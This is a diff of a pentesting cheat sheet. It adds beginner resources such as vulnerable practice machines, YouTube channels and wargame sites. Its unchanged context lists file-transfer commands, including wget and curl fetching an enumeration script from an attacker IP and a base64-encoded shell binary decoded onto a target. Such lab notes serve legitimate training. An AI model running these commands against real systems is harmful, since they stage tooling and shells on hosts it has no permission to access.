@@ -51,7 +51,10 @@ Enumeration Scripts: *Linux* - [LinEnum](https://github.com/rebootuser/LinEnum.g
 
 - **Transferring Files:** `python3 -m http.server 8000`, `wget http://10.10.14.1:8000/linenum.sh`, `curl http://10.10.14.1:8000/linenum.sh -o linenum.sh`, `scp linenum.sh user@remotehost:/tmp/linenum.sh`, `base64 shell -w 0`, `echo f0VMRgIBAQAAAAAAAAAAAAIAPgABAAAA... <SNIP> ...lIuy9iaW4vc2gAU0iJ51JXSInmDwU | base64 -d > shell`, `echo f0VMRgIBAQAAAAAAAAAAAAIAPgABAAAA... <SNIP> ...lIuy9iaW4vc2gAU0iJ51JXSInmDwU | base64 -d > shell`, `file shell`, `md5sum shell`
 
-- **Starting Out:**
+- **Starting Out:** Vulnerable Machines/Applications: [OWASP Juice Shop](https://owasp.org/www-project-juice-shop/), [Metasploitable 2](https://docs.rapid7.com/metasploit/metasploitable-2-exploitability-guide/), [Metasploitable 3](https://github.com/rapid7/metasploitable3) - [ms3](https://github.com/rapid7/metasploitable3/wiki/Vulnerabilities), [DVWA](https://github.com/digininja/DVWA)
+YouTube Channels: [IppSec](https://www.youtube.com/channel/UCa6eh7gCkpPo5XXUDfygQQA), [VbScrub](https://www.youtube.com/channel/UCpoyhjwNIWZmsiKNKpsMAQQ), [STOK](https://www.youtube.com/channel/UCQN2DsjnYH60SFBIA6IkNwg), [LiveOverflow](https://www.youtube.com/channel/UClcE-kVhqyiHCcjYwcpfj9w)
+Blogs: [0xdf hacks stuff](https://0xdf.gitlab.io/)
+Tutorial Websites: [Under The Wire](https://underthewire.tech/wargames), [Over The Wire](https://overthewire.org/wargames/), 
 
 
 # Windows Privilege Escalation
